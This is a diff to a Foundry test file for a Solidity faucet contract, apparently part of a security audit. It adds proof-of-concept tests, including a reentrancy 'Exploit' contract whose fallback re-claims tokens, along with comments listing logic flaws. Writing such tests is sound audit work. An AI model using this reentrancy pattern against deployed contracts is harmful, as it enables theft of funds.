@@ -4,7 +4,7 @@ pragma solidity ^0.8.30;
 import {Test, console} from "../lib/lib/forge-std/src/Test.sol";
 import {RaiseBoxFaucet} from "../src/RaiseBoxFaucet.sol";
 import {Ownable} from "@openzeppelin/contracts/access/Ownable.sol";
-import {DeployRaiseboxContract} from "../script/DeployRaiseBox.s.sol";
+import {DeployRaiseboxContract} from "../script/DeployRaiseBoxFaucet.s.sol";
 
 import {IERC20} from "@openzeppelin/contracts/token/ERC20/IERC20.sol";
 import {ERC20} from "@openzeppelin/contracts/token/ERC20/ERC20.sol";
@@ -31,7 +31,7 @@ contract TestRaiseBoxFaucet is Test {
     address raiseBoxFaucetContractAddress;
 
     // test constants
-    uint256 public constant INITIAL_SUPPLY_MINTED = 1000000000 * 10 ** 18;
+    uint256 public constant INITIAL_SUPPLY_MINTED = 1_000_000_000 * 10 ** 18;
 
     /**
      * @dev Helper function to simulate time passing since testing environment doesn't work as expected
@@ -819,5 +819,101 @@ contract TestRaiseBoxFaucet is Test {
             raiseBoxFaucet.getFaucetTotalSupply() != 0,
             "Token Mint: Supply should equal amount minted"
         );
+    }
+
+    function test_DenialOfServiceAfterHundredUserClaimedFaucetWithInOneDay() public {
+        uint256 numberOfUser = 100;
+        
+        for (uint160 i = 1; i <= numberOfUser; i++) {
+            address user = address(i+100);
+            vm.startPrank(user);
+            raiseBoxFaucet.claimFaucetTokens();
+            uint256 userBalance = raiseBoxFaucet.balanceOf(user);
+            assertEq(userBalance,raiseBoxFaucet.faucetDrip());
+            vm.stopPrank();
+        }
+
+        // After 100th user claimed withIn 24 Hour, The protocol completemely block the drips of token and sepolia Eth indeed the cooldown period had been passed, due to the dailyclaimlimit has not been reset.
+        advanceBlockTime(block.timestamp + 3 days);
+        vm.roll(200);
+        address user101 = makeAddr("USER-101");
+        vm.startPrank(user101);
+        vm.expectRevert();
+        raiseBoxFaucet.claimFaucetTokens();
+    }
+
+    function test_BurnFunctionCanBurnTheSpecifiedAmount() public {
+        uint256 burnAmount = 2e18;
+
+        assertTrue(
+            raiseBoxFaucet.getFaucetTotalSupply() == INITIAL_SUPPLY_MINTED,
+            "Total supply should be equal to Intial supply minted"
+        );
+
+        vm.prank(owner);
+        raiseBoxFaucet.burnFaucetTokens(burnAmount);
+        assertEq(raiseBoxFaucet.getFaucetTotalSupply(), INITIAL_SUPPLY_MINTED - burnAmount );
+
+    }
+
+        // Logic Error in Daily Reset
+        // Problem: Daily claim count reset happens after the daily limit check, causing permanent lockout once limit is reached.
+        // Impact: Once dailyClaimCount reaches dailyClaimLimit, the function will always revert forever, even after 24 hours.
+        // Fix: Move daily reset logic to the beginning of the function before any checks.
+
+
+        // Incorrect Burn Logic
+        // Problem: burnFaucetTokens transfers entire contract balance to owner but only burns amountToBurn.
+        // Impact: Owner receives entire contract token balance but only burns the specified amount, effectively stealing the difference.
+        // Fix: Should burn directly from contract:
+
+
+        // Unused State Variable
+        // Problem: blockTime is set once at deployment and never used:
+        // Impact: No functional bug, but misleading - suggests it tracks current time when it's actually static.
+        // Fix: Remove this variable as it serves no purpose.
+
+        // Mint Logic Too Restrictive
+        // Problem: Can only mint when contract balance ≤ 1000 tokens, but initial supply is 1 billion:
+        // Impact: After deployment with 1B tokens, owner can never mint again because balance will always be > 1000 tokens.
+        // Fix: Remove this condition or make it check if contract is actually low on tokens.
+
+        // Inconsistent Daily Reset Logic
+        // Problem: Two different daily reset mechanisms using different tracking variables:
+        // Impact: dailyDrips and dailyClaimCount can reset at different times, causing inconsistent daily limits.
+        // Fix: Use consistent time tracking for both resets.
+
+        // SPDX License Typo
+        // Problem: Incorrect spelling in license identifier:
+        // Could cause issues with verification platforms
+
+    function test_ReentrancyFor2xToken() public {
+        Exploit exploit = new Exploit(raiseBoxFaucetContractAddress);
+
+        exploit.claim2xTokens();
+        uint256 sepoliaEthReceivedByAttacker = address(exploit).balance;
+        uint256 tokenReceivedByAttacker = raiseBoxFaucet.balanceOf(address(exploit));
+
+        assertEq(sepoliaEthReceivedByAttacker, raiseBoxFaucet.sepEthAmountToDrip(), "Sepolia Eth hasn't transferred");
+        assertEq(tokenReceivedByAttacker,(raiseBoxFaucet.faucetDrip() * 2 ), "Token not received");
+    }
+    
+}
+
+
+contract Exploit {
+
+    RaiseBoxFaucet raiseBoxFaucet;
+
+    constructor (address _raiseBoxFaucet) {
+        raiseBoxFaucet = RaiseBoxFaucet(payable(_raiseBoxFaucet));
+    }
+
+    function claim2xTokens() public  {
+        raiseBoxFaucet.claimFaucetTokens();
+    }
+
+    fallback() external payable {
+        raiseBoxFaucet.claimFaucetTokens();
     }
 }
